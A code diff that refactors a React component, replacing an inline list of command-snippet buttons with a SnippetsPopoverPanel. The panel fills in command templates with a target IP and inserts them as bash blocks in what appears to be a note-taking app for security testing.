-                          {filteredSnippets.map((cmd) => (
-                            <button
-                              key={cmd.id}
-                              type="button"
-                              onClick={() => {
-                                const resolved = interpolateCommand(cmd.commandTemplate, {
-                                  ...globalVars,
-                                  targetIp: resolveMachineTargetIp(selectedMachine, globalVars.targetIp),
-                                });
-                                insertAtCursor(`\n\`\`\`bash\n# ${cmd.title}\n${resolved}\n\`\`\`\n`);
-                                setSnippetPopoverOpen(false);
-                              }}
-                              className="w-full px-2 py-1 rounded text-left hover:bg-surface-sunken flex flex-col cursor-pointer"
-                            >
-                              <span className="font-semibold text-accent text-[11px] truncate">{cmd.title}</span>
-                              <code className="text-[10px] text-secondary font-mono truncate">{cmd.commandTemplate}</code>
-                            </button>
-                          ))}
-                        </div>
-                      </div>
+                    {activeToolbarPopover === 'snippets' && (
+                      <SnippetsPopoverPanel
+                        cheatsheets={cheatsheets}
+                        query={snippetQuery}
+                        onQueryChange={setSnippetQuery}
+                        onClose={closeToolbarPopover}
+                        align="right"
+                        showHeader={false}
+                        showCategoryBadge={false}
+                        placeholder={`Search ${cheatsheets.length} commands...`}
+                        onSelect={(cmd) => {
+                          const resolved = interpolateCommand(cmd.commandTemplate, {
+                            ...globalVars,
+                            targetIp: resolveMachineTargetIp(selectedMachine, globalVars.targetIp),
+                          });
+                          insertAtCursor(`\n\`\`\`bash\n# ${cmd.title}\n${resolved}\n\`\`\`\n`);
+                          closeToolbarPopover();
+                        }}
+                      />
                     )}
                   </div>
                 </ScrollFade>
